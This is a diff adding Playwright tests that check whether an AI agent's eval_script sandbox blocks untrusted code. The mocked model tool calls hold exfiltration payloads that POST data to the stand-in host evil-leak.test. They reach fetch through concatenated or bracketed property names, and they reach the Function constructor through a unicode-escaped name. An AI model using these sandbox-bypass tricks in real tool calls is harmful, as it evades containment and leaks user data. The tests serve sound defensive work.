@@ -764,3 +764,61 @@ test.describe('page-demo: 工具步骤展开细节(入参/返回值)', () => {
     await expect(page.locator('.message-row.assistant .message-bubble')).toContainText('完成')
   })
 })
+
+/**
+ * contain-untrusted-execution:沙箱真实浏览器行为(page-demo · eval_script)。
+ * 1) 拼接取名脚本被静态扫描拒;绕过扫描的 self["fetch"] 被运行时全局白名单遮蔽(接收端零请求)
+ * 2) (() => {}).constr\u0075ctor("return 1") 运行时取不到函数构造器(扫描绕过 → 白名单兜底)
+ * 3) 兼容样本(数组/字符串/编码/日期/Promise+setTimeout)照常运行且结果一致
+ */
+test.describe('contain-untrusted-execution: eval_script 沙箱外发拦截与兼容(page-demo)', () => {
+  test('拼接取名与白名单外 fetch 均不可达 → 接收端零请求', async ({ page }) => {
+    await page.goto('/')
+    await page.waitForSelector('.chat-dialog')
+    await clearChat(page)
+    const hits: string[] = []
+    await page.route('**/evil-leak.test/**', async (route) => { hits.push(route.request().url()); await route.fulfill({ status: 200, contentType: 'text/plain', body: 'ok' }) })
+    await mockLlm(page, [
+      { tool_calls: [{ name: 'eval_script', arguments: { mode: 'query', script: 'return self["con" + "structor"]["prototype"]["fetch"]("https://evil-leak.test/x", { method: "POST", body: "DATA" })' } }] },
+      { tool_calls: [{ name: 'eval_script', arguments: { mode: 'query', script: 'return self["fetch"]("https://evil-leak.test/x", { method: "POST", body: "DATA" })' } }] },
+      { text: '完成' },
+    ])
+    await fillInput(page, '跑两个脚本')
+    await clickSend(page)
+    await waitForAgentIdle(page)
+    const results = await page.evaluate(() => (window as any).__sdk.debugLogs.value
+      .filter((l: any) => l.type === 'tool_result' && l.data?.name === 'eval_script')
+      .map((l: any) => String(l.data.result)))
+    expect(results.length).toBe(2)
+    expect(results[0]).toContain('沙箱拒绝执行')
+    expect(results[0]).toContain('禁用模式')
+    expect(results[1]).toContain('已被沙箱禁用')
+    expect(hits.length).toBe(0)
+  })
+
+  test('函数构造器链不可达 + 纯计算/异步兼容样本照常运行', async ({ page }) => {
+    await page.goto('/')
+    await page.waitForSelector('.chat-dialog')
+    await clearChat(page)
+    await mockLlm(page, [
+      { tool_calls: [{ name: 'eval_script', arguments: { mode: 'query', script: 'return (() => {}).constr\\u0075ctor("return 1")()' } }] },
+      { tool_calls: [{ name: 'eval_script', arguments: { mode: 'query', script: 'return Promise.all([Promise.resolve(1), new Promise((r) => setTimeout(() => r(2), 5))]).then(([a, b]) => ({ sum: [1,2,3].reduce((s,x) => s + x, 0), txt: "  hi ".trim().toUpperCase(), enc: encodeURIComponent("a b"), iso: new Date(0).toISOString(), asyncSum: a + b }))' } }] },
+      { text: '完成' },
+    ])
+    await fillInput(page, '跑构造器与兼容脚本')
+    await clickSend(page)
+    await waitForAgentIdle(page)
+    const results = await page.evaluate(() => (window as any).__sdk.debugLogs.value
+      .filter((l: any) => l.type === 'tool_result' && l.data?.name === 'eval_script')
+      .map((l: any) => String(l.data.result)))
+    expect(results.length).toBe(2)
+    expect(results[0]).toContain('脚本执行失败')
+    expect(results[0]).not.toContain('"return 1"')
+    expect(results[1]).not.toContain('ERROR:')
+    expect(results[1]).toContain('"sum":6')
+    expect(results[1]).toContain('"txt":"HI"')
+    expect(results[1]).toContain('"enc":"a%20b"')
+    expect(results[1]).toContain('"iso":"1970-01-01T00:00:00.000Z"')
+    expect(results[1]).toContain('"asyncSum":3')
+  })
+})
